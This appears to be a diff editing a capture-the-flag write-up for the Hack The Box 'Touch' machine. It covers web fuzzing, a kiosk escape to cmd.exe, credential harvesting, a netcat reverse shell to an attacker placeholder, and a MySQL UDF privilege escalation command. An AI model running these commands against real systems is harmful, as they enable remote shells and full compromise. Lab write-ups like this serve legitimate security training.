@@ -17,7 +17,7 @@ draft: false
 nmap -sSV 10.129.88.119 --min-rate 1000
 ```
 
-![](/uploads/HTB-Touch-nmap.png)Port 8443 may be a web service. Accessing from browser lead to the web Nexion DocReader![](/uploads/HTB-Touch-DocReader-Login.png)
+![](/uploads/HTB/Touch/HTB-Touch-nmap.png)Port 8443 may be a web service. Accessing it from a browser leads to the Nexion DocReader web application.![](/uploads/HTB/Touch/HTB-Touch-DocReader-Login.png)
 
 ## **1.2. Web Application**
 
@@ -37,7 +37,7 @@ ffuf -u http://10.129.88.119:8443/FUZZ -w /usr/share/seclists/Discovery/Web-Cont
 
 ![](/uploads/HTB/Touch/HTB-Touch-path-fuzzing-1.png)
 
-First fuzz only found `/api` exist. Continue fuzzing from that API slug others
+The first fuzz only found that `/api` exists. Continue fuzzing from that API path to find others.
 
 ```bash
 ffuf -u http://10.129.88.119:8443/api/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt -k -t 50 -mc all -fc 404,302
@@ -45,47 +45,47 @@ ffuf -u http://10.129.88.119:8443/api/FUZZ -w /usr/share/seclists/Discovery/Web-
 
 ![](/uploads/HTB/Touch/HTB-Touch-path-fuzzing-2.png)
 
-Found `/api/status`. Call that API to get the response
+Found `/api/status`. Call that API to get the response.
 
 ![](/uploads/HTB/Touch/HTB-Touch-DocReader-status.png)Gotcha! Found the serial!
 
 # **2. User Shell**
 
-With the found serial, login to the web![](/uploads/HTB/Touch/HTB-Touch-DocReader-homepage.png)
+With the serial found, log in to the web application.![](/uploads/HTB/Touch/HTB-Touch-DocReader-homepage.png)
 
-There are 2 credentials of passport and printer on the dashboard. Attempt to RDP with those accounts
+There are 2 credentials, for the passport scanner and the printer, on the dashboard. Attempt to RDP with those accounts.
 
-RDP to machine with Passport Scanner credentials require **booking ref** and **last name.** We are already provide in the description of the machine 
+RDP to the machine with the Passport Scanner credentials requires a **booking ref** and **last name.** We are already provided with them in the description of the machine:
 
 > In the Layover machine, you uncovered a name and a booking confirmation code. Maybe they'll come in handy here? Jenny Crawford / KS7X2M
 
 ![](/uploads/HTB/Touch/HTB-Touch-web-RDP-Scanner.png)
 
-After filling the 2 details, we arrived to the Passport Scan. That's where the Scanner works. ![](/uploads/HTB/Touch/HTB-Touch-web-RDP-Scan.png)
+After filling in the 2 details, we arrive at the Passport Scan, where the Scanner works.![](/uploads/HTB/Touch/HTB-Touch-web-RDP-Scan.png)
 
 > Make what's right to wrong… Expected behaviors: Scanner is on ⇒ Test case: Scanner is off
 
-Scanning while scanner is off show an error screen with a link![](/uploads/HTB/Touch/HTB-Touch-web-RDP-Scan-error.png)Click on that link will land us to a web browser (Edge). That's a done deal, as we can call `C:\\Windows\\System32\\cmd.exe` from search bar to obtain a user shell![](/uploads/HTB/Touch/HTB-Touch-web-user-shell.png)
+Scanning while the scanner is off shows an error screen with a link.![](/uploads/HTB/Touch/HTB-Touch-web-RDP-Scan-error.png)Clicking that link lands us in a web browser (Edge). That's a done deal, as we can call `C:\\Windows\\System32\\cmd.exe` from the search bar to obtain a user shell.![](/uploads/HTB/Touch/HTB-Touch-web-user-shell.png)
 
 # **3. Root Shell**
 
-Setup a reverse shell back to my machine by uploading `nc.exe` 
+Set up a reverse shell back to my machine by uploading `nc.exe`:
 
 ```
 nc.exe -e cmd.exe <kali-ip> <kali-port>
 ```
 
-Enumerate on `C:\Program Files` directory, found `HTB Airways` folder. As the folder is the application of the challenge, there might some interesting credentials or configuration on that.![](/uploads/HTB/Touch/HTB-Touch-windows-Tree-Airways.png)Found DB creds on `database/index.tx`. However, no other creds or intersting information found from user creds.![](/uploads/HTB/Touch/HTB-Touch-window-DB-user-creds.png)The database is loading config from `C:\ProgramData\HTB Airways` folders. Check that folder, cannot read file `db-config.ini`. ![](/uploads/HTB/Touch/HTB-Touch-windows-ProgramData-folder.png)Reading file `refresh-dates.bat` reveal MySQL root credentials![](/uploads/HTB/Touch/HTB-Touch-windows-MySQL-root-creds.png)It is abnormal to have root credentials of MySQL. That might be a potential path for full system compromise. MySQL in windows often run as `NT Authority\System.` Investigate further on this path to spawn a shell from MySQL.
+Enumerate the `C:\Program Files` directory and find the `HTB Airways` folder. As the folder is the application of the challenge, there might be some interesting credentials or configuration in it.![](/uploads/HTB/Touch/HTB-Touch-windows-Tree-Airways.png)Found DB creds in `database/index.ts`. However, no other creds or interesting information were found with the user creds.![](/uploads/HTB/Touch/HTB-Touch-window-DB-user-creds.png)The database loads its config from the `C:\ProgramData\HTB Airways` folder. Checking that folder, we cannot read the file `db-config.ini`.![](/uploads/HTB/Touch/HTB-Touch-windows-ProgramData-folder.png)Reading the file `refresh-dates.bat` reveals the MySQL root credentials.![](/uploads/HTB/Touch/HTB-Touch-windows-MySQL-root-creds.png)It is abnormal to have root credentials of MySQL. That might be a potential path to full system compromise. MySQL on Windows often runs as `NT Authority\System`. Investigate this path further to spawn a shell from MySQL.
 
-The MySQL user have both `FILE` and `SUPER` privileges, which open gates for UDF attack vectors![](/uploads/HTB/Touch/HTB-Touch-window-MySQL-root-privileges.png)
+The MySQL user has both `FILE` and `SUPER` privileges, which opens the door to UDF attack vectors.![](/uploads/HTB/Touch/HTB-Touch-window-MySQL-root-privileges.png)
 
-`secure_file_priv` is null, which rule out the standard way![](/uploads/HTB/Touch/HTB-Touch-MySQL-secure-file-priv.png)
+`secure_file_priv` is null, which rules out the standard way.![](/uploads/HTB/Touch/HTB-Touch-MySQL-secure-file-priv.png)
 
-Check the permission of the MySQL plugin folder. As any authenticated user have modify permissions, we can upload our own plugin to create a system exec function![](/uploads/HTB/Touch/HTB-Touch-windows-plugin-folder.png)
+Check the permissions of the MySQL plugin folder. As any authenticated user has modify permissions, we can upload our own plugin to create a system exec function.![](/uploads/HTB/Touch/HTB-Touch-windows-plugin-folder.png)
 
-Locate the pre-built MySQL UDF system exec![](/uploads/HTB/Touch/HTB-Touch-windows-locate-mysql-udf.png)
+Locate the pre-built MySQL UDF system exec.![](/uploads/HTB/Touch/HTB-Touch-windows-locate-mysql-udf.png)
 
-Create UDF function and triggered it
+Create the UDF function and trigger it:
 
 ```bash
 C:\MySQL\bin\mysql.exe -u root -p"HTB@irw4ys_DB!2026" -h 127.0.0.1 -P 3306 -e "create function sys_eval returns string soname 'lib_mysqludf_sys_64.dll';"
